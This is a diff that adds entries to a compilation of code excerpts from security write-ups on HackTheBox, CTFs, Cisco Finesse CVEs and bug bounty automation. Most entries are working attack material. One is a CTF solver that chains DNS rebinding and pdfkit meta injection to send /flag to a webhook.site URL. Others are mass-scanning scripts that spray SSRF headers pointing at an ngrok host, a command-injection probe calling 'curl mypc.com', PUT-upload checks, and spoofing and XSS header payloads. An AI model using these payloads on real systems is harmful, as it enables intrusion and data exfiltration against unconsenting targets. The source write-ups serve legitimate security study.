@@ -1498,3 +1498,619 @@ User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (
 Accept: */*
 Connection: close
 ```
+
+## 94. HackTheBox “Down” Walkthrough | TheHiker
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<VirtualHost *:80>
+ # The ServerName directive sets the request scheme, hostname and port that
+ # the server uses to identify itself. This is used when creating
+ # redirection URLs. In the context of virtual hosts, the ServerName
+ # specifies what hostname must appear in the request's Host: header to
+ # match this virtual host. For the default virtual host (this file) this
+ # value is not decisive as it is used as a last resort host regardless.
+ # However, you must set it for any further virtual host explicitly.
+ #ServerName www.example.com
+ ServerAdmin webmaster@localhost
+ DocumentRoot /var/www/html
+ # Available loglevels: trace8, ..., trace1, debug, info, notice, warn,
+ # error, crit, alert, emerg.
+ # It is also possible to configure the loglevel for particular
+ # modules, e.g.
+ #LogLevel info ssl:warn
+ ErrorLog ${APACHE_LOG_DIR}/error.log
+ CustomLog ${APACHE_LOG_DIR}/access.log combined
+ # For most configuration files from conf-available/, which are
+ # enabled or disabled at a global level, it is possible to
+ # include a line for only one particular virtual host. For example the
+ # following line enables the CGI configuration for this host only
+ # after it has been globally disabled with "a2disconf".
+ #Include conf-available/serve-cgi-bin.conf
+</VirtualHost>
+# vim: syntax=apache ts=4 sw=4 sts=4 sr noet
+```
+
+## 95. HackTheBox “Down” Walkthrough | TheHiker
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Is it down or just me?</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <header>
+        <img src="/logo.png" alt="Logo">
+        <h2>Is it down or just me?</h2>
+    </header>
+    <div class="container">
+<?php
+if ( isset($_GET['expertmode']) && $_GET['expertmode'] === 'tcp' ) {
+  echo '<h1>Is the port refused, or is it just you?</h1>
+        <form id="urlForm" action="index.php?expertmode=tcp" method="POST">
+            <input type="text" id="url" name="ip" placeholder="Please enter an IP." required><br>
+            <input type="number" id="port" name="port" placeholder="Please enter a port number." required><br>
+            <button type="submit">Is it refused?</button>
+        </form>';
+} else {
+  echo '<h1>Is that website down, or is it just you?</h1>
+        <form id="urlForm" action="index.php" method="POST">
+            <input type="url" id="url" name="url" placeholder="Please enter a URL." required><br>
+            <button type="submit">Is it down?</button>
+        </form>';
+}
+if ( isset($_GET['expertmode']) && $_GET['expertmode'] === 'tcp' && isset($_POST['ip']) && isset($_POST['port']) ) {
+  $ip = trim($_POST['ip']);
+  $valid_ip = filter_var($ip, FILTER_VALIDATE_IP);
+  $port = trim($_POST['port']);
+  $port_int = intval($port);
+  $valid_port = filter_var($port_int, FILTER_VALIDATE_INT);
+  if ( $valid_ip && $valid_port ) {
+    $rc = 255; $output = '';
+    $ec = escapeshellcmd("/usr/bin/nc -vz $ip $port");
+    exec($ec . " 2>&1",$output,$rc);
+    echo '<div class="output" id="outputSection">';
+    if ( $rc === 0 ) {
+      echo "<font size=+1>It is up. It's just you! 😝</font><br><br>";
+      echo '<p id="outputDetails"><pre>'.htmlspecialchars(implode("\n",$output)).'</pre></p>';
+    } else {
+      echo "<font size=+1>It is down for everyone! 😔</font><br><br>";
+      echo '<p id="outputDetails"><pre>'.htmlspecialchars(implode("\n",$output)).'</pre></p>';
+    }
+  } else {
+    echo '<div class="output" id="outputSection">';
+    echo '<font color=red size=+1>Please specify a correct IP and a port between 1 and 65535.</font>';
+  }
+} elseif (isset($_POST['url'])) {
+  $url = trim($_POST['url']);
+  if ( preg_match('|^https?://|',$url) ) {
+    $rc = 255; $output = '';
+    $ec = escapeshellcmd("/usr/bin/curl -s $url");
+    exec($ec . " 2>&1",$output,$rc);
+    echo '<div class="output" id="outputSection">';
+    if ( $rc === 0 ) {
+      echo "<font size=+1>It is up. It's just you! 😝</font><br><br>";
+      echo '<p id="outputDetails"><pre>'.htmlspecialchars(implode("\n",$output)).'</pre></p>';
+    } else {
+      echo "<font size=+1>It is down for everyone! 😔</font><br><br>";
+    }
+  } else {
+    echo '<div class="output" id="outputSection">';
+    echo '<font color=red size=+1>Only protocols http or https allowed.</font>';
+  }
+}
+?>
+</div>
+</div>
+<footer>© 2024 isitdownorjustme LLC</footer>
+</body>
+</html>
+```
+
+## 96. HackTheBox “Down” Walkthrough | TheHiker
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+$url = trim($_POST['url']);
+  if ( preg_match('|^https?://|',$url) ) {
+    $rc = 255; $output = '';
+    $ec = escapeshellcmd("/usr/bin/curl -s $url");
+    exec($ec . " 2>&1",$output,$rc);
+```
+
+## 97. understanding http headers a bug bounty hunters guide to hidden secrets %EF%B8%8F f52c5b297668
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/resource HTTP/1.1
+Host: example.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36
+Accept: application/json
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Authorization: Bearer YOUR_ACCESS_TOKEN
+Cache-Control: no-cache
+Connection: keep-alive
+Content-Length: 1234
+Content-Type: application/json
+Cookie: sessionId=abc123; otherCookie=value
+DNT: 1
+Forwarded: for=192.0.2.60; proto=https; by=203.0.113.43
+From: user@example.com
+If-Match: "e0023aa4e"
+If-None-Match: "67ab43", "54ed21"
+Origin: https://example.com
+Pragma: no-cache
+Referer: https://example.com/previous-page
+TE: Trailers
+Upgrade-Insecure-Requests: 1
+X-Forwarded-For: 203.0.113.195
+X-Forwarded-Host: example.com
+X-Forwarded-Proto: https
+X-Frame-Options: DENY
+X-XSS-Protection: 1; mode=block
+X-Content-Type-Options: nosniff
+Strict-Transport-Security: max-age=31536000; includeSubDomains
+X-Request-ID: 123e4567-e89b-12d3-a456-426614174000
+X-Correlation-ID: 123e4567-e89b-12d3-a456-426614174001
+X-Real-IP: 203.0.113.195
+# Additional headers for bug bounty testing:
+X-Originating-IP: 198.51.100.99  # Helps in bypassing security mechanisms
+X-Client-IP: 198.51.100.99       # Can be used to test IP restrictions
+X-Remote-IP: 198.51.100.99       # Can help check for IP-based filtering
+X-Remote-Addr: 198.51.100.99     # Alternative for spoofing IP
+X-Wap-Profile: http://example.com/wap.xml  # Can be used to trigger specific user-agent-based responses
+X-Requested-With: XMLHttpRequest  # Identifies AJAX requests
+X-Forwarded-For: 127.0.0.1        # Test for SSRF and bypass IP-based restrictions
+X-Custom-Header: test"onmouseover="alert(1)  # Checks for header-based XSS
+X-HTTP-Method-Override: DELETE    # Can be used to override request methods
+X-Forwarded-By: 192.168.1.1       # Can help bypass WAF rules
+X-Forwarded-Server: internal.local # Useful for testing misconfigurations
+X-CSRF-Token: fake_token          # Tests CSRF validation
+X-Api-Version: v1.0               # Checks if different API versions exist
+X-Original-URL: /admin            # Can expose hidden endpoints
+X-Rewrite-URL: /etc/passwd        # May trigger LFI vulnerabilities
+{
+  "userId": 1,
+  "title": "Large JSON payload for testing",
+  "body": "This is a large JSON payload meant to test the handling of large HTTP requests. " +
+          "It includes multiple headers to ensure security and proper handling by the server. " +
+          "The payload itself can contain various types of data, but for the purpose of this test, " +
+          "we will keep it simple yet sizable.",
+  "extraField1": "Extra data 1",
+  "extraField2": "Extra data 2",
+  "nestedObject": {
+    "nestedField1": "Nested data 1",
+    "nestedField2": "Nested data 2",
+    "deeplyNestedObject": {
+      "deepNestedField1": "Deep nested data 1",
+      "deepNestedField2": "Deep nested data 2"
+    }
+  },
+  "arrayField": [
+    "Item 1",
+    "Item 2",
+    "Item 3",
+    {
+      "arrayNestedObjectField1": "Array nested data 1",
+      "arrayNestedObjectField2": "Array nested data 2"
+    }
+  ]
+}
+```
+
+## 98. Facebook Bug Bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Example of a vulnerable endpoint (demonstration only)
+@app.route('/api/auth', methods=['POST'])
+def authenticate():
+    user_data = request.get_json()
+    # Vulnerable implementation
+    if user_data['token'] == stored_token:
+        return jsonify({"status": "authenticated"})
+```
+
+## 99. Cisco Finesse Server Side Request Forgery (CVE-2024–20404)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /gadgets/metadata HTTP/2
+Host: <target>:8445
+Cookie: timeBeforeFailover=1695808242310; timeBeforeAttemptingLoginInIframe=1695808244317; attemptsMade=1; seqNumberGenerated=1; finesse_ag_extension=<extension>; activeDeviceId4000=SEPD4AD717A03F6; timeBeforeLoadingOtherSide=1695808249678
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/117.0
+Accept: application/json
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Referer: https://<target>:8445/desktop/container;jsessionid=90aE172355707490406528141464742B/?locale=en_US
+Content-Type: application/json
+Content-Length: 127
+Origin: https://<target>:8445
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Te: trailers
+{"contexth":{"container":"default","language":"en","country":"US","locale":"en_US"},"gadgets":[{"url":"http://127.0.0.1:8444"}]}
+```
+
+## 100. Cisco Finesse Remote File Inclusion (CVE-2024–20405)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /gadgets/ifr?container=default&mid=0&nocache=0&country=US&lang=en&view=default&refresh=86400&up_id=6000&up_order=14&up_urlPrefs=%7B%22gadgetHeight%22%3A%22280%22%2C%22viewId%22%3A%2256BC5CCE8C37467EA4D4EFA8371258BC%22%2C%22filterId%22%3A%22agentStateLog.id%3DCL%20teamName%22%2C%22scheme%22%3A%22https%22%2C%22hostname%22%3A%22cuica.<target>%22%2C%22port%22%3A%228444%22%7D&up_country=US&up_language=en&up_locale=en_US&up_host=<target>&up_hostPort=8445&up_extension=<extension>&up_xmppDomain=<target>&up_pubsubDomain=pubsub.<target>&up_restHost=<target>&up_mobileAgentMode=undefined&up_mobileAgentDialNumber=undefined&up_scheme=https&up_localhostFQDN=<target>&up_localhostPort=8082&up_teamId=1&up_teamName=Default&up_systemAuthMode=NON_SSO&up_compatibilityMode=false&up_toasterNotificationTimeout=8&up_navItemRoute=%23%2FmyHistory&up_speechRecognitionHighlights=problem%2C%20solution%2C%20defect%2C%20issue%2C%20summary%2C%20glitch%2C%20resolved%2C%20resolution&up_cceSkillTargetId=5515&up_enableDropParticipantFor=supervisor_only&up_dropParticipant=agents&up_CCDContainer=true&up_externalServerHost=https%3A%2F%2F<target>%3A8445&up_deploymentType=UCCE&up_peripheralId=5000&up_messages=%7B%22select.agent.message%22%3A%22Select%20an%20Agent%20from%20Team%20Performance%20Gadget%22%7D&up_gadgetInfo=undefined&st=john.doe:john.doe:appid:cont:url:0:default&url=http%3A%2F%2F<IP>%3A<port>%2Fcuicui%2Fgadget%2FLiveData%2FLiveDataGadget.xml%3FgadgetHeight%3D280%26viewId%3D56BC5CCE8C37467EA4D4EFA8371258BC%26filterId%3DagentStateLog.id%3DCL%2520teamName HTTP/2
+Host: <target>:8445
+Cookie: timeBeforeFailover=1695819521188; timeBeforeAttemptingLoginInIframe=1695819523191; attemptsMade=1; seqNumberGenerated=1; finesse_ag_extension=<extension>; activeDeviceId4000=SEPD4AD717A03F6; timeBeforeLoadingOtherSide=1695810942373
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/117.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Referer: https://<target>:8445/desktop/container/?locale=en_US&fromlogout=true
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: iframe
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Te: trailers
+```
+
+## 101. Nuclei Cheat Sheet (Basic → Advanced)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+request analysis
+payload testing
+false positive verification
+```
+
+## 102. pdf.exe | 0xL4ugh v5 CTF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import os
+import time
+from urllib.request import urlopen
+from flask import Flask, request, send_from_directory, jsonify, abort
+from werkzeug.utils import secure_filename
+import pdfkit
+# ---
+app = Flask(__name__)
+BASE_DIR = os.path.dirname(os.path.abspath(__file__))
+SHARED_DIR = os.path.join(BASE_DIR, 'reports')
+os.makedirs(SHARED_DIR, exist_ok=True)
+# ---
+def get_system_report(content_disposition="attachment; filename=\"report.txt\""):
+    """
+    Generates the text report containing system info.
+    """
+    report = f"{content_disposition}\n\n"
+    report += os.popen("uname -a && echo && uptime && echo && whoami").read()
+    return report
+def fetch_pdf_report(data_uri, filename):
+    """
+    Parses the data URI and constructs the report content.
+    Returns the report string on success, or None on failure.
+    """
+    try:
+        response = urlopen(data_uri)
+        info = response.info()
+        
+        raw_body = response.read()
+        cd_header = info.get("Content-Disposition")
+        
+        if cd_header:
+            final_cd = f'{cd_header}; id="{raw_body}"; filename="{filename}"'
+        else:
+            final_cd = f'attachment; filename="{filename}"'
+        return get_system_report(final_cd)
+    except Exception:
+        return None
+# ---
+@app.route('/generate', methods=['GET'])
+def generate_pdf():
+    data_uri = request.args.get('data')
+    if not data_uri:
+        return jsonify({"error": "Missing 'data' parameter"}), 400
+    
+    if not data_uri.startswith("data:plain/text"):
+        return jsonify({"error": "Invalid data format"}), 400
+    timestamp = int(time.time())
+    filename = f"report_{timestamp}.pdf"
+    
+    content = fetch_pdf_report(data_uri, filename)
+    if content is None:
+        return jsonify({"error": "Failed to fetch report content"}), 500
+    
+    output_path = os.path.join(SHARED_DIR, filename)
+    try:
+        pdfkit.from_string(content, output_path)
+        return jsonify({"message": "PDF generated", "filename": filename})
+    except Exception:
+        return jsonify({"error": "Failed to generate PDF"}), 500
+# ---
+@app.route('/pdfs', methods=['GET'])
+def list_pdfs():
+    files = [f for f in os.listdir(SHARED_DIR) if f.endswith('.pdf')]
+    return jsonify({"files": files})
+# ---
+@app.route('/pdfs/<filename>', methods=['GET'])
+def download_pdf(filename):
+    safe_filename = secure_filename(filename)
+    
+    if safe_filename != filename:
+        return abort(400, description="Invalid filename")
+        
+    file_path = os.path.join(SHARED_DIR, safe_filename)
+    if not os.path.exists(file_path):
+        return abort(404, description="File not found")
+    return send_from_directory(SHARED_DIR, safe_filename, as_attachment=True)
+# ---
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=5000)
+```
+
+## 103. pdf.exe | 0xL4ugh v5 CTF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+"use client";
+import { useEffect, useState } from "react";
+import { getPdfs } from "../actions";
+const PASSWORD = "REDACTED";
+export default function Home() {
+  const [files, setFiles] = useState<string[]>([]);
+  const [authed, setAuthed] = useState(false);
+  useEffect(() => {
+    if (typeof window !== "undefined") {
+      setAuthed(localStorage.getItem("passcode") === PASSWORD);
+    }
+  }, []);
+  useEffect(() => {
+    if (authed) {
+      getPdfs().then((data) => setFiles(data.files));
+    }
+  }, [authed]);
+  if (!authed) {
+    return <main style={{textAlign:'center',marginTop:'20vh'}}><h2>Login required</h2></main>;
+  }
+  return (
+    <main>
+      <h1>PDF List</h1>
+      <table style={{ width: '100%', borderCollapse: 'collapse', marginTop: '1em' }}>
+        <thead>
+          <tr>
+            <th style={{ textAlign: 'left', borderBottom: '2px solid var(--accent)', padding: '0.5em' }}>File Name</th>
+          </tr>
+        </thead>
+        <tbody>
+          {files.length === 0 ? (
+            <tr><td style={{ padding: '0.5em' }}>No PDFs found.</td></tr>
+          ) : (
+            files.map((file) => (
+              <tr key={file}>
+                <td style={{ padding: '0.5em', borderBottom: '1px solid #4442' }}>{file}</td>
+              </tr>
+            ))
+          )}
+        </tbody>
+      </table>
+    </main>
+  );
+}
+```
+
+## 104. pdf.exe | 0xL4ugh v5 CTF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+if (!dangerouslyAllowLocalIP) {
+    const { hostname } = new URL(href)
+    let ips = [hostname]
+    if (!isIP(hostname)) {
+      const records = await lookup(hostname, {
+        family: 0,
+        all: true,
+        hints: ALL,
+      }).catch((_) => [{ address: hostname }])
+      ips = records.map((record) => record.address)
+    }
+    const privateIps = ips.filter((ip) => isPrivateIp(ip))
+    if (privateIps.length > 0) {
+      Log.error(
+        'upstream image',
+        href,
+        'resolved to private ip',
+        JSON.stringify(privateIps)
+      )
+      throw new ImageError(400, '"url" parameter is not allowed')
+    }
+  }
+  const res = await fetch(href, {
+    signal: AbortSignal.timeout(7_000),
+    redirect: 'manual',
+  }).catch((err) => err as Error)
+```
+
+## 105. pdf.exe | 0xL4ugh v5 CTF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+const res = await fetch(href, {
+  signal: AbortSignal.timeout(7_000),
+  redirect: 'manual',
+})
+```
+
+## 106. pdf.exe | 0xL4ugh v5 CTF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import requests
+import time
+paylaod = "http%3A%2F%2F7f000001.8efac8ce.rbndr.us%3A5000%2Fgenerate%3Fdata%3Ddata%3Aplain%2Ftext%250AContent-Disposition%3A%253Cmeta%2520name%3D%2522pdfkit-post-file%2522%2520content%3D%2522%2522%253E%2520%253Cmeta%2520name%3D%2522pdfkit-leak-data%2522%2520content%3D%2522%2Fflag%2522%253E%2520%253Cmeta%2520name%3D%2522pdfkit-https%3A%2F%2Fwebhook.site%2F71f66f91-fb0d-4b79-b78a-d4b1ebfcb036%2F%3Fq%3D--%2522%2520content%3D%2522--cache-dir%2522%253E%2Ccanelo"
+r =  f"http://pdf.webctf.online/_next/image?url={paylaod}&w=256&q=75&"
+print("Attack started check your webhook")
+while True:
+    _ = requests.get(r)
+    time.sleep(0.1)
+```
+
+## 107. automate bug bounty using Ethred
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from threading import Thread
+from time import sleep
+import multiprocessing
+class Ethred:
+    """
+    # example code
+    def command(argv_1, number):
+        os.system(f"sleep 2")
+        print(argv_1, number)
+    Ethred(
+        5,
+        timeout=3
+    )(
+        open("e.txt").readlines(),
+        command
+    )
+    """
+    def __init__(self, number_of_threads, timeout=None) -> None:
+        self.stop_at = number_of_threads
+        self.c = 0
+        self.e = 0
+        self.r = lambda *args: 0
+        self.timeout_sleep = timeout
+    def timeout(self, f, *args):
+        p = multiprocessing.Process(target=f, args=args)
+        p.start()
+        p.join(self.timeout_sleep)
+        if p.is_alive():
+            p.kill()
+            p.join()
+    def _do(self, a, b) -> None:
+        self.timeout(self.r, a, b)
+        self.c -= 1
+    def __call__(self, v: list, f) -> None:
+        self.r.__code__ = f.__code__
+        for i in v:
+            i = i.strip()
+            try:
+                while 1:
+                    if self.c < self.stop_at:
+                        Thread(target=self._do, args=[i, self.e]).start()
+                        self.c += 1
+                        self.e += 1
+                        break
+                    else:
+                        sleep(0.1)
+            except KeyboardInterrupt:
+                exit("bye bye")
+```
+
+## 108. automate bug bounty using Ethred
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import requests
+requests.get("https://website.com/?command=curl%20mypc.com")
+```
+
+## 109. automate bug bounty using Ethred
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+def dc(domain, number):
+    import requests
+    requests.get(f"https://{domain}/?command=curl%20mypc.com")
+```
+
+## 110. automate bug bounty using Ethred
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+def dc(domain, number):
+    import requests
+    ssrfed = "14a2-185-175-35-148.ngrok.io"
+    requests.get(
+        f"https://{domain}/",
+        headers={
+            "Referer": f"http://{ssrfed}/{domain}/ref",
+            "Contact": f"{domain}@{ssrfed}",
+            "X-Wap-Profile": f"http://{ssrfed}/{domain}wap.xml",
+            "Forwarded": f"for={ssrfed};by={ssrfed};host={ssrfed}",
+            "From": f"{domain}@{ssrfed}",
+            "X-Forwarded-For": f"{ssrfed}/{domain}",
+            "X-Real-IP": f"{ssrfed}/{domain}",
+            "X-Originating-IP": f"{ssrfed}/{domain}",
+            "X-Client-IP": f"{ssrfed}/{domain}",
+            "True-Client-IP": f"{ssrfed}/{domain}",
+            "Client-IP": f"{ssrfed}/{domain}",
+            "CF-Connecting_IP": f"{ssrfed}/{domain}"
+        }
+    )
+    requests.get(
+        f"https://{domain}/",
+        headers={
+            "Referer": f"http://{ssrfed}/{domain}/ref",
+            "Contact": f"{domain}@{ssrfed}",
+            "X-Wap-Profile": f"http://{ssrfed}/{domain}wap.xml",
+            "Forwarded": f"for={ssrfed};by={ssrfed};host={ssrfed}",
+            "From": f"{domain}@{ssrfed}",
+            "X-Forwarded-For": f"{ssrfed}/{domain}",
+            "X-Real-IP": f"{ssrfed}/{domain}",
+            "X-Originating-IP": f"{ssrfed}/{domain}",
+            "X-Client-IP": f"{ssrfed}/{domain}",
+            "True-Client-IP": f"{ssrfed}/{domain}",
+            "Client-IP": f"{ssrfed}/{domain}",
+            "CF-Connecting_IP": f"{ssrfed}/{domain}"
+        }
+    )
+    print(number)
+Ethred(
+    500,
+    10
+)(
+    open("all_the_subdomains.txt").readlines(),
+    dc
+)
+```
+
+## 111. automate bug bounty using Ethred
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+def do(host, n):
+    import requests
+    try:
+        requests.put(
+            f"http://{host}/qwtmhewqtvyuewmtgyuewbte.html",
+            data="123eyal123e",
+            allow_redirects=False
+        )
+        r = requests.get(f"http://{host}/qwtmhewqtvyuewmtgyuewbte.html", allow_redirects=False)
+        if "123eyal123e" in r.text:
+            print(host, n)
+    except requests.exceptions.RequestException:
+        pass
+Ethred(
+    300,
+    10
+)(
+    open("all_the_subdomains.txt").readlines(),
+    do
+)
+```
+
+## 112. How I hacked hackers in Voorivex Hunt Event
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl --request GET --url https://api.securitytrails.com/v1/history/notsafe.shop/dns/a --header 'apikey: MY-API-KEY' >> security-trails-IPs.txt
+cat security-trails-IPs.txt | grep -oE "(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)" | sort -u >> unique-ips.txt
+```
